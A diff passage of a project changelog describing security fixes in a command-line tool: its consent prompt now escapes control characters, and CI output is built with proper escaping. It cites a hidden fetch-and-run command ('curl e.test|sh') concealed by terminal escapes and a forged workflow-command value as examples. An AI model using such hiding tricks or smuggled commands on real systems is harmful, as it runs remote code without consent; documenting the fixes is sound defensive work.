@@ -110,6 +110,22 @@ under the project's former name) are documented in the
   exit codes are unchanged; only the text of the output differs, and a forged
   line now prints as ordinary text on one line. A test fails CI on any new raw
   `::cmd` in `scripts/` or in a workflow `run:` block.
+- **`canary overlay add` shows the commands it asks consent for as they will
+  run (#1963).** The consent list printed each `command-succeeds` check from the
+  overlay's own `.canary/doctor.json` raw, so a CR and an ESC erase-line inside
+  an argument could hide `curl e.test|sh` behind a harmless `npm run lint`. Each
+  id and argv element is now quoted, with every hidden character shown as
+  `\xHH`, so `"sh" "-c" "a b"` and `"sh" "-c" "a" "b"` read differently. A
+  manifest whose command holds a control, format or line-separator character is
+  refused as invalid: `overlay add` names it and asks nothing, and
+  `canary doctor` reports it and runs none of its checks. `canary doctor` check
+  lines and audience names, `overlay list --conflicts`, `overlay lint`, and the
+  git output that `overlay add` and `overlay update` relay (remote sideband text
+  included) now print that text inert; git keeps its lines, and a CR no longer
+  overwrites one. The ingest reporter's `::warning` quoted the server's answer
+  raw, so a body holding `\n::error::forged` started a second workflow command
+  in a consumer's CI; it is now built with the runner's escaping. Exit codes,
+  the consent default (no) and every `--json` shape are unchanged.
 - **A PR can no longer post a live mention, link or image through guardian
   (#1956).** The guardian sticky comment showed a weak test's title and a diff
   path with only `|` escaped, so a title like `x @octocat closes #12
